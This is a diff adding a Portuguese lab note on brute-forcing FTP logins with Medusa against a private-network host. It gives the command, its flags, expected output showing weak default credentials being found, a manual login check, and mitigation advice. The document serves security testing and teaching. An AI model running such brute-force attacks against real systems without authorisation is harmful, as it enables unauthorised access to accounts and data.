@@ -1,0 +1,39 @@
+# O comando abaixo usa o medusa com as listas criadas e executa o teste de força bruta no FTP verificando 
+#se o serviço FTP aceita credenciais fracas.
+
+medusa -h 192.168.0.104 \
+  -U wordlists/usuarios.txt \
+  -P wordlists/senhas.txt \
+  -M ftp -t 1 -T 1 -f
+
+#descrição dos parametros
+-U e -P: arquivos de usuários e senhas.
+-M ftp: módulo de autenticação FTP.
+-t 1 -T 1: limita a concorrência do teste.
+-f: interrompe a tentativa para uma conta após encontrar uma combinação válida
+
+# O resultado do comando deverá ser esse abaixo:
+Medusa v2.2 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
+
+ACCOUNT CHECK: [ftp] Host: 192.168.0.104 (1 of 1, 0 complete) User: admin (1 of 3, 0 complete) Password: 123456 (1 of 3 complete)
+ACCOUNT CHECK: [ftp] Host: 192.168.0.104 (1 of 1, 0 complete) User: admin (1 of 3, 0 complete) Password: password (2 of 3 complete)
+ACCOUNT CHECK: [ftp] Host: 192.168.0.104 (1 of 1, 0 complete) User: admin (1 of 3, 0 complete) Password: msfadmin (3 of 3 complete)
+ACCOUNT CHECK: [ftp] Host: 192.168.0.104 (1 of 1, 0 complete) User: user (2 of 3, 1 complete) Password: 123456 (1 of 3 complete)
+ACCOUNT CHECK: [ftp] Host: 192.168.0.104 (1 of 1, 0 complete) User: user (2 of 3, 1 complete) Password: password (2 of 3 complete)
+ACCOUNT CHECK: [ftp] Host: 192.168.0.104 (1 of 1, 0 complete) User: user (2 of 3, 1 complete) Password: msfadmin (3 of 3 complete)
+ACCOUNT CHECK: [ftp] Host: 192.168.0.104 (1 of 1, 0 complete) User: msfadmin (3 of 3, 2 complete) Password: 123456 (1 of 3 complete)
+ACCOUNT CHECK: [ftp] Host: 192.168.0.104 (1 of 1, 0 complete) User: msfadmin (3 of 3, 2 complete) Password: password (2 of 3 complete)
+ACCOUNT CHECK: [ftp] Host: 192.168.0.104 (1 of 1, 0 complete) User: msfadmin (3 of 3, 2 complete) Password: msfadmin (3 of 3 complete)
+ACCOUNT FOUND: [ftp] Host: 192.168.0.104 User: msfadmin Password: msfadmin [SUCCESS]
+
+#Validação: se o Medusa indicar sucesso, confirme manualmente com o cliente FTP e liste apenas o diretório inicial:
+ftp 192.168.0.104
+# O resultado do comando deverá ser:
+Connected to 192.168.0.104.
+220 (vsFTPd 2.3.4)
+Name (192.168.0.104:kali):
+
+#Registre se a autenticação funcionou e encerre com bye. Não é necessário baixar arquivos.
+#Mitigação: desativar FTP quando não for necessário, preferir SFTP, eliminar credenciais 
+#padrão, aplicar limitação de tentativas e monitorar falhas de login.
+
